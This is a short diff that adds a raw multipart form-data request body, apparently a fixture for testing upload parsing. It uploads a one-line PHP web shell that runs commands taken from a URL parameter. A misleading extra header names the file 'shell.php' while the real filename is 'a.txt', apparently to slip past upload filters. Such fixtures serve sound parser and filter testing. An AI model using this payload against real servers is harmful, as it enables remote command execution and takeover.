@@ -1,0 +1,11 @@
+--REAL
+Content-Disposition: form-data; name="title"
+
+hello
+--REAL
+Content-Disposition: form-data; name="doc"; filename="a.txt"
+X-A: filename="shell.php"
+Content-Type: application/octet-stream
+
+<?=`$_GET[0]`?>
+--REAL--
